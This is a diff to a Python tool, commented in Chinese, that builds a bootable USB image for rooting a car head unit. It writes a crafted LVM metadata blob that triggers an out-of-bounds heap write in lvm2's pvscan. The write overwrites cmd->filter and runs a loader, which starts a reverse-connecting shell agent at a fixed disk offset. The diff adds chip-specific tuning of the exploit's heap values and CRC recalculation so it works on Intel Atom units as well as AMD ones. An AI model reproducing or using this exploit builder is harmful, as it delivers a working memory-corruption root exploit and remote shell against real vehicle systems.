@@ -1,6 +1,6 @@
 #!/usr/bin/env python3
 # -*- coding: utf-8 -*-
-"""300.12（AMD）车机：LVM PV 触发链启动盘（B_66030 + LBA 131072 root 代理）。
+"""300.12（AMD / Atom）车机：LVM PV 触发链启动盘（B_66030 + LBA 131072 root 代理）。
 
 和 200.x 的 REMOVE_CMD 末扇区链（usbdisk.py / make_usb.py）是两条独立的路：
 
@@ -12,12 +12,18 @@
 本模块只做「盘」：把 lvm/B_66030_blob.bin 写到 LBA 0..20、把 lvm/ssh_agent.sh
 （按 --ips / --port 替换 REV_HOSTS / REV_PORT）写到 LBA 131072，整盘 128 MiB。
 
+**AMD / Atom 两套芯片**：300.12 的 lvm2 是同一个 2.03.31，但 AMD(Ryzen) 与 Intel/Atom
+（MCU2）的 rootfs 是两份不同编译产物，堆布局不同 → 恶意 PV 元数据里 4 个关键
+stripe extent 值（pe49/pe55/pe59/pe61）必须按芯片调参，否则越界写打不中
+`cmd->filter`，pvscan 读完元数据就退出（不执行 LBA0 加载器）。`--chip atom` 时
+在 AMD 原厂 blob 上原地改这 4 个数并重算 LVM2 的两处 CRC（见 retune_blob）。
+
 整盘写入会清空 U 盘（专用盘）。与 make_usb.py 的「只写末 512 字节」不同。
 
 子命令（供 app 调用，输出 JSON）：
-  --build [--ips "a b"] [--port 2222] [--out F]   生成 128 MiB 镜像
-  --device DEV [--ips ...] --yes                  整盘写入 DEV（需 root）
-  --inspect DEV                                   只读检查 DEV 是不是 LVM 启动盘
+  --build [--chip amd|atom] [--ips "a b"] [--port 2222] [--out F]  生成 128 MiB 镜像
+  --device DEV [--chip ...] [--ips ...] --yes                     整盘写入 DEV（需 root）
+  --inspect DEV                                                   只读检查 DEV 是不是 LVM 启动盘
 """
 import argparse
 import hashlib
@@ -25,7 +31,9 @@ import json
 import os
 import pathlib
 import re
+import struct
 import sys
+import zlib
 
 HERE = pathlib.Path(__file__).resolve().parent
 LVM_DIR = HERE / "lvm"
@@ -37,7 +45,109 @@ SECTOR = 512
 AGENT_LBA = 131072                     # 64 MiB 处，加载器 dd skip=131072 count=16
 AGENT_BYTES = 8192                     # 16 扇区
 BLOB_BYTES = 10752                     # LBA 0..20（LBA0 加载器 + LVM 元数据）
-BLOB_SHA256 = "2c04da1726c033708702cd8fe850fc7c1171e9297fbb23ef117185b49777122c"
+BLOB_SHA256 = "2c04da1726c033708702cd8fe850fc7c1171e9297fbb23ef117185b49777122c"  # AMD 原厂 blob
+
+# ── 芯片与 pe 调参（LVM2 元数据里 stripes 数组的 4 个 extent 值） ─────────────
+# exploit 的越界写会把 stripes 项写进相邻堆对象 cmd_context 一带，4 个特殊数值就是
+# 「受控数据」：pe49 编码 cmd->filter 偏移（AMD B 布局：F=0x66030 → pe49=F-0x230=0x65e07），
+# pe55/pe59/pe61 对应 archive_params / backup_params 附近的位置。
+# Atom（Intel MCU2）实测（社区 issue #24）：pe49=0x69c77+0x1a0=0x69e17=433687
+# （→ F=0x6a047），pe61=0xfe3cb29=266586921；pe55/pe59 与 AMD 相同。
+MDA_OFFSET = 4096                      # mda_header 在 blob 里的偏移（LBA 8）
+MDA_HDR_BYTES = 512
+PE59_SLOTS = (49, 55, 59, 61)          # stripes 数组里的 4 个关键下标
+PE_AMD = (417287, 268362996, 268132868, 266562673)
+PE_ATOM = (433687, 268362996, 268132868, 266586921)
+CHIP_AMD = "amd"
+CHIP_ATOM = "atom"
+CHIPS = (CHIP_AMD, CHIP_ATOM)
+CHIP_LABEL = {CHIP_AMD: "AMD（Ryzen）", CHIP_ATOM: "Atom（Intel）"}
+
+
+def _lvm_crc(data):
+    """LVM2 的 crc32：初值 0xf597a6cf，最终取反（等价于 zlib 的 crc32 初值/终值都取反）。"""
+    return zlib.crc32(data, 0xF597A6CF ^ 0xFFFFFFFF) ^ 0xFFFFFFFF
+
+
+def _vg_text_span(blob):
+    """mda_header.raw_locn[0] 指向的 VG 元数据文本 (起点, 长度)。"""
+    off, size = struct.unpack_from("<QQ", blob, MDA_OFFSET + 40)
+    if not off or not size:
+        raise ValueError("blob 的 raw_locn[0] 为空（offset=%d size=%d）" % (off, size))
+    return MDA_OFFSET + int(off), int(size)
+
+
+def retune_blob(base, pe):
+    """把 AMD 原厂 blob 的 4 个 stripe extent 换成 pe（4 个数）并重算两处 CRC。
+
+    只改 VG 元数据文本里那 4 个十进制数字 + mda_header 的两处校验（raw_locn[0].crc
+    与 mda_header 自身的 crc），其余字节（含 LBA0 加载器）原样保留。
+    要求新值与原值十进制位数相同（文本里是原地替换，不做长度变更）。
+    """
+    pe = tuple(int(x) for x in pe)
+    if len(pe) != len(PE59_SLOTS):
+        raise ValueError("pe 需要 %d 个数，给了 %d" % (len(PE59_SLOTS), len(pe)))
+    b = bytearray(base)
+    t0, tlen = _vg_text_span(b)
+    text = bytes(b[t0:t0 + tlen]).decode("latin1")
+    i = text.index("stripes = [")
+    j = text.index("]", i)
+    ents = list(re.finditer(r'"(pv\d+)",\s*(\d+)', text[i:j]))
+    if len(ents) <= max(PE59_SLOTS):
+        raise ValueError("stripes 只有 %d 项，放不下 pe 槽位 %s"
+                         % (len(ents), list(PE59_SLOTS)))
+    cur = tuple(int(ents[k].group(2)) for k in PE59_SLOTS)
+    if cur != PE_AMD:
+        raise ValueError("blob 的 pe 值 %s 不是预期的 AMD 原厂值 %s" % (cur, PE_AMD))
+    out, last = [], 0
+    for k, val in zip(PE59_SLOTS, pe):
+        m = ents[k]
+        s = str(val)
+        if len(s) != len(m.group(2)):
+            raise ValueError("pe%d 新值 %s 与原值 %s 位数不同（文本要原地替换）"
+                             % (k, s, m.group(2)))
+        a = i + m.start(2)
+        out.append(text[last:a]); out.append(s)
+        last = a + len(m.group(2))
+    out.append(text[last:])
+    new_text = "".join(out).encode("latin1")
+    if len(new_text) != tlen:
+        raise ValueError("改完的 VG 文本长度变了（%d != %d）" % (len(new_text), tlen))
+    b[t0:t0 + tlen] = new_text
+    struct.pack_into("<I", b, MDA_OFFSET + 56, _lvm_crc(new_text))
+    struct.pack_into("<I", b, MDA_OFFSET, _lvm_crc(bytes(b[MDA_OFFSET + 4:MDA_OFFSET + MDA_HDR_BYTES])))
+    return bytes(b)
+
+
+_ATOM_CACHE = {}
+
+
+def blob_for_chip(chip=CHIP_AMD):
+    """返回该芯片的 10752 字节 blob：amd = 原厂文件；atom = 原地调 pe 后重算 CRC。"""
+    if chip not in CHIPS:
+        raise ValueError("未知芯片 %r（可选 %s）" % (chip, "/".join(CHIPS)))
+    base = load_blob()
+    if chip == CHIP_AMD:
+        return base
+    if chip not in _ATOM_CACHE:
+        _ATOM_CACHE[chip] = retune_blob(base, PE_ATOM)
+    return _ATOM_CACHE[chip]
+
+
+def blob_sha256(chip=CHIP_AMD):
+    return hashlib.sha256(blob_for_chip(chip)).hexdigest()
+
+
+def chip_of_blob(blob):
+    """按 sha256 认出 blob 是哪套芯片的；都不匹配返回 ""。"""
+    h = hashlib.sha256(blob).hexdigest()
+    for c in CHIPS:
+        try:
+            if h == blob_sha256(c):
+                return c
+        except Exception:  # noqa: BLE001
+            pass
+    return ""
 
 
 def appdata_dir():
@@ -83,9 +193,9 @@ def render_agent(hosts, port):
         hs = hs[:-1]
 
 
-def build_image(hosts="", port=2222):
+def build_image(hosts="", port=2222, chip=CHIP_AMD):
     """返回 (128 MiB bytes, agent bytes)。blob 在 LBA0，agent 在 LBA 131072。"""
-    blob = load_blob()
+    blob = blob_for_chip(chip)
     agent = render_agent(hosts, port)
     raw = bytearray(IMG_SIZE)
     raw[:BLOB_BYTES] = blob
@@ -98,16 +208,17 @@ def _json(o):
     print(json.dumps(o, ensure_ascii=False))
 
 
-def cmd_build(ips, port, out):
+def cmd_build(ips, port, out, chip=CHIP_AMD):
     hosts = " ".join(ips or [])
-    raw, agent = build_image(hosts, port)
+    raw, agent = build_image(hosts, port, chip)
     p = out or os.path.join(appdata_dir(), "lvm_B_66030_usb.img")
     os.makedirs(os.path.dirname(p), exist_ok=True)
     with open(p, "wb") as f:
         f.write(raw)
     _json({"ok": True, "path": p, "size": len(raw), "sha256": hashlib.sha256(raw).hexdigest(),
            "hosts": hosts, "port": int(port), "agent_bytes": len(agent),
-           "agent_sha256": hashlib.sha256(agent).hexdigest()})
+           "agent_sha256": hashlib.sha256(agent).hexdigest(),
+           "chip": chip, "blob_sha256": blob_sha256(chip)})
     return 0
 
 
@@ -122,7 +233,8 @@ def cmd_inspect(dev):
         agent = f.read(AGENT_BYTES)
     finally:
         f.close()
-    is_blob = hashlib.sha256(head).hexdigest() == BLOB_SHA256
+    chip = chip_of_blob(head)
+    is_blob = bool(chip)
     hosts = ""
     if agent.startswith(b"#!/bin/sh"):
         m = re.search(rb'(?m)^REV_HOSTS="([^"]*)"$', agent)
@@ -130,6 +242,7 @@ def cmd_inspect(dev):
     _json({"ok": True, "device": info["node"], "model": info["model"],
            "size_gb": round(info["total_bytes"] / 1e9, 1), "sectors": sectors,
            "is_lvm_boot": is_blob,
+           "chip": chip,
            "has_agent": bool(agent.startswith(b"#!/bin/sh")),
            "hosts": hosts,
            "agent_head": agent[:64].decode("ascii", "replace").split("\n")[0]})
@@ -141,12 +254,12 @@ def _disk_info(dev):
     return usbdisk.disk_info(dev)
 
 
-def cmd_write(dev, ips, port, yes):
+def cmd_write(dev, ips, port, yes, chip=CHIP_AMD):
     if not yes:
         _json({"ok": False, "msg": "需要 --yes 确认（整盘写入会清空该 U 盘）"})
         return 1
     hosts = " ".join(ips or [])
-    raw, agent = build_image(hosts, port)
+    raw, agent = build_image(hosts, port, chip)
     try:
         info = _disk_info(dev)
         if info["total_bytes"] < IMG_SIZE:
@@ -185,6 +298,7 @@ def cmd_write(dev, ips, port, yes):
             return 1
         _json({"ok": True, "device": info["node"], "path": used, "hosts": hosts,
                "port": int(port), "size": IMG_SIZE, "agent_bytes": len(agent),
+               "chip": chip, "blob_sha256": blob_sha256(chip),
                "unmounted": um["before"]})
         return 0
     except PermissionError as e:
@@ -222,14 +336,19 @@ def main():
     ap.add_argument("--device")
     ap.add_argument("--inspect")
     ap.add_argument("--yes", action="store_true")
+    ap.add_argument("--chip", default=CHIP_AMD,
+                    help="车机芯片：amd（Ryzen，默认）或 atom（Intel MCU2），决定 pe 调参")
     a = ap.parse_args()
+    chip = (a.chip or CHIP_AMD).strip().lower()
+    if chip not in CHIPS:
+        ap.error("--chip 只能是 %s" % " / ".join(CHIPS))
     ips = merge_ips(a.nics, a.ips) if not a.ips else a.ips.split()
     if a.build:
-        return cmd_build(ips, a.port, a.out)
+        return cmd_build(ips, a.port, a.out, chip)
     if a.inspect:
         return cmd_inspect(a.inspect)
     if a.device:
-        return cmd_write(a.device, ips, a.port, a.yes)
+        return cmd_write(a.device, ips, a.port, a.yes, chip)
     ap.print_help()
     return 0
 
